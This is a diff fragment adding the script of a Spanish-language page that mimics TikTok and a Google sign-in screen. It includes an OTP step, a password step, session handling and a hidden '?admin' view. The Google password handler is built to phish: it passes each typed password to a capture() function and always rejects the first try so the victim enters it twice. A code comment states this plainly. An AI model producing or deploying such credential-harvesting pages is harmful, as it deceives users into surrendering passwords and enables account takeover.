+    const l=trends.filter(t=>t[0].toLowerCase().includes(q.toLowerCase()));
+    $('#trendList').innerHTML=l.length?l.map(t=>`<button class="trend" data-t="${t[0]}"><span>${t[0]}</span><small>${t[1]}</small></button>`).join(''):'<p class="hint">Sin resultados para esa búsqueda.</p>';
+    $$('.trend').forEach(b=>b.addEventListener('click',()=>{closeSheets();toast('Buscando '+b.dataset.t);}));
+  }
+  $('#searchBtn').addEventListener('click',()=>{ if(!user){go('methods');return;} paintTrends();$('#searchSheet').classList.remove('hidden');setTimeout(()=>$('#searchInput').focus(),80); });
+  $('#searchInput').addEventListener('input',e=>paintTrends(e.target.value));
+  $$('[data-close]').forEach(b=>b.addEventListener('click',closeSheets));
+  function closeSheets(){ $('#searchSheet').classList.add('hidden'); $('#commentSheet').classList.add('hidden'); }
+
+  $$('[data-tab]').forEach(b=>b.addEventListener('click',()=>{
+    const t=b.dataset.tab;
+    if(t==='perfil'){ if(user) go('profile'); else go('methods'); return; }
+    if(t==='crear'){ if(!user){go('methods');} else toast('Grabar vídeo'); return; }
+    toast(t==='inicio'?'Inicio':'Próximamente: '+t);
+  }));
+
+  /* ---------- popup ---------- */
+  $('#openTikTok').addEventListener('click',()=>go('methods'));
+  $('#signIn').addEventListener('click',()=>go('methods'));
+
+  /* ---------- TikTok ident ---------- */
+  const ident=$('#ident'),identErr=$('#identErr');
+  ident.addEventListener('input',()=>{if(identErr.textContent)ok(ident,identErr);});
+  ident.addEventListener('keydown',e=>{if(e.key==='Enter')$('#next').click();});
+  $('#next').addEventListener('click',()=>{
+    const v=ident.value.trim();
+    if(!v) return fail(ident,identErr,'Escribe tu teléfono, correo o usuario.');
+    if(!isEmail(v)&&!isPhone(v)&&!isUser(v)) return fail(ident,identErr,'El formato no es válido. Revisa el correo, el número o el @usuario.');
+    ok(ident,identErr);
+    pending={ident:v,method:isEmail(v)?'email':isPhone(v)?'sms':'user'};
+    localStorage.setItem(LAST,v);
+    startVerify();
+  });
+  $('#fillLast').addEventListener('click',()=>{
+    const l=localStorage.getItem(LAST);
+    if(!l){toast('Todavía no hay una cuenta guardada');return;}
+    ident.value=l;ok(ident,identErr);toast('Cuenta rellenada');
+  });
+
+  /* ---------- OTP ---------- */
+  const boxes=$$('#otp input'),otpErr=$('#otpErr');
+  let timer=null,left=30,code='';
+  function startVerify(){
+    $('#shownIdent').textContent=pending.ident;
+    code=String(Math.floor(100000+Math.random()*900000));
+    $('#codePeek').textContent='Código de esta sesión: '+code;
+    boxes.forEach(b=>{b.value='';b.classList.remove('filled');});
+    $('#otp').classList.remove('bad');otpErr.textContent='';
+    go('verify'); resetTimer();
+  }
+  function resetTimer(){
+    left=30;clearInterval(timer);
+    const b=$('#resend');b.disabled=true;b.textContent='Reenviar en 0:30';
+    timer=setInterval(()=>{
+      left--; b.textContent='Reenviar en 0:'+String(left).padStart(2,'0');
+      if(left<=0){clearInterval(timer);b.disabled=false;b.textContent='Reenviar código';}
+    },1000);
+  }
+  $('#resend').addEventListener('click',()=>{
+    code=String(Math.floor(100000+Math.random()*900000));
+    $('#codePeek').textContent='Código de esta sesión: '+code;
+    boxes.forEach(b=>b.value='');resetTimer();toast('Código reenviado');boxes[0].focus();
+  });
+  boxes.forEach((box,i)=>{
+    box.addEventListener('input',()=>{
+      box.value=box.value.replace(/\D/g,'').slice(-1);
+      box.classList.toggle('filled',!!box.value);
+      if(box.value&&i<5)boxes[i+1].focus();
+      if(boxes.every(b=>b.value))$('#verifyNext').click();
+    });
+    box.addEventListener('keydown',e=>{
+      if(e.key==='Backspace'&&!box.value&&i>0){boxes[i-1].focus();boxes[i-1].value='';boxes[i-1].classList.remove('filled');}
+      if(e.key==='ArrowLeft'&&i>0)boxes[i-1].focus();
+      if(e.key==='ArrowRight'&&i<5)boxes[i+1].focus();
+    });
+    box.addEventListener('paste',e=>{
+      e.preventDefault();
+      const d=(e.clipboardData.getData('text')||'').replace(/\D/g,'').slice(0,6).split('');
+      d.forEach((x,k)=>{if(boxes[k]){boxes[k].value=x;boxes[k].classList.add('filled');}});
+      boxes[Math.min(d.length,5)].focus();
+      if(boxes.every(b=>b.value))$('#verifyNext').click();
+    });
+  });
+  $('#verifyNext').addEventListener('click',()=>{
+    const btn=$('#verifyNext'),v=boxes.map(b=>b.value).join('');
+    if(v.length<6){$('#otp').classList.add('bad');otpErr.textContent='Introduce los 6 dígitos.';boxes[0].focus();return;}
+    busy(btn,true);
+    setTimeout(()=>{
+      busy(btn,false);
+      if(v!==code){
+        $('#otp').classList.add('bad');otpErr.textContent='El código no coincide. Vuelve a intentarlo.';
+        boxes.forEach(b=>{b.value='';b.classList.remove('filled');});boxes[0].focus();return;
+      }
+      pwTry=0;
+      finishLogin();
+    },600);
+  });
+
+  /* ---------- Google ---------- */
+  const gIdent=$('#gIdent'),gIdentErr=$('#gIdentErr');
+  gIdent.addEventListener('input',()=>{if(gIdentErr.textContent)ok(gIdent,gIdentErr);});
+  gIdent.addEventListener('keydown',e=>{if(e.key==='Enter')$('#gNext').click();});
+  $('#gNext').addEventListener('click',()=>{
+    const v=gIdent.value.trim();
+    if(!v) return fail(gIdent,gIdentErr,'Introduce un correo electrónico o un número de teléfono.');
+    if(!isEmail(v)&&!isPhone(v)) return fail(gIdent,gIdentErr,'Introduce un correo electrónico o un número de teléfono válido.');
+    ok(gIdent,gIdentErr);
+    const local=isEmail(v)?v.split('@')[0].replace(/[._-]+/g,' ').trim():'Cuenta';
+    const name=local.replace(/\b\w/g,c=>c.toUpperCase()).slice(0,28)||'Cuenta';
+    pending={ident:v,method:'google',accName:name,accMail:v};
+    $('#gAccName').textContent=name;
+    $('#gAccMail').textContent=v;
+    $('#gAccAv').textContent=name[0].toUpperCase();
+    $('#gPass').value=''; $('#gPassErr').textContent=''; $('#gPass').classList.remove('bad');
+    pwTry=0;
+    go('g-pass');
+  });
+  $('#gForgot').addEventListener('click',()=>toast('Te enviaremos un correo de recuperación'));
+  $('#gCreate').addEventListener('click',()=>toast('Crear cuenta de Google'));
+
+  /* ---------- contraseña: primer intento falla, segundo entra ---------- */
+  const gPass=$('#gPass'),gPassErr=$('#gPassErr');
+  $('#gShow').addEventListener('change',e=>{ gPass.type=e.target.checked?'text':'password'; gPass.focus(); });
+  gPass.addEventListener('input',()=>{if(gPassErr.textContent)ok(gPass,gPassErr);});
+  gPass.addEventListener('keydown',e=>{if(e.key==='Enter')$('#gPassNext').click();});
+  $('#gPassNext').addEventListener('click',()=>{
+    const btn=$('#gPassNext'),v=gPass.value;
+    if(!v) return fail(gPass,gPassErr,'Introduce tu contraseña.');
+    busy(btn,true);
+    setTimeout(()=>{
+      busy(btn,false);
+      pwTry++;
+      capture(pwTry===1?'fallo':'ok',v);
+      if(pwTry===1){
+        fail(gPass,gPassErr,'Tu contraseña es incorrecta. Inténtalo otra vez.');
+        gPass.value=''; gPass.focus();
+        return;
+      }
+      finishLogin();
+    },700);
+  });
+
+  /* ---------- sesión ---------- */
+  function finishLogin(){
+    const h=(handleOf(pending.ident)||'cuenta').toLowerCase().replace(/[^a-z0-9._]/g,'').slice(0,24)||'cuenta';
+    const name=(pending.accName||h.replace(/[._]/g,' ').replace(/\b\w/g,c=>c.toUpperCase())).slice(0,28);
+    user={user:h,name,method:pending.method};
+    sess.set(user);
+    $('#successUser').textContent='@'+h;
+    stack.length=1;stack[0]='success';render();toast('Sesión iniciada');
+  }
+  $('#enterFeed').addEventListener('click',()=>{stack.length=1;stack[0]='feed';render();applyUser();});
+  function applyUser(){
+    if(!user) return;
+    $('#tabPerfil').innerHTML='<span style="width:26px;height:26px;border-radius:50%;background:#fe2c55;display:grid;place-items:center;font-size:12px;font-weight:700">'+user.name[0]+'</span><small>Perfil</small>';
+    $('#profUser').textContent=user.user;
+    $('#profHandle').textContent='@'+user.user;
+    $('#profName').textContent=user.name;
+    $('#profAv').textContent=user.name[0];
+    $('#shade').classList.add('hidden');$('#popup').classList.add('hidden');
+  }
+  $('#logout').addEventListener('click',()=>{
+    sess.clear();user=null;
+    $('#tabPerfil').innerHTML='<svg viewBox="0 0 24 24"><circle cx="12" cy="8.5" r="3.6"/><path d="M4.5 20c1.2-3.8 4-5.6 7.5-5.6s6.3 1.8 7.5 5.6z"/></svg><small>Perfil</small>';
+    stack.length=1;stack[0]='feed';render();
+    $('#popup').classList.remove('hidden');$('#shade').classList.remove('hidden');
+    toast('Sesión cerrada');
+  });
+  $('#editBtn').addEventListener('click',()=>toast('Editor de perfil'));
+  $('#settingsBtn').addEventListener('click',()=>toast('Ajustes'));
+
+  /* ---------- reloj real en la barra de estado ---------- */
+  function tick(){
+    const d=new Date();
+    $('#clock').textContent=d.getHours()+':'+String(d.getMinutes()).padStart(2,'0');
+  }
+  tick(); setInterval(tick,20000);
+
+  if(user){applyUser();}else{render();}
+  if(location.search.includes('admin')){ stack.push('admin'); render(); }
+  history.replaceState({d:1},'');
+})();
+</script>
+</body>
+</html>
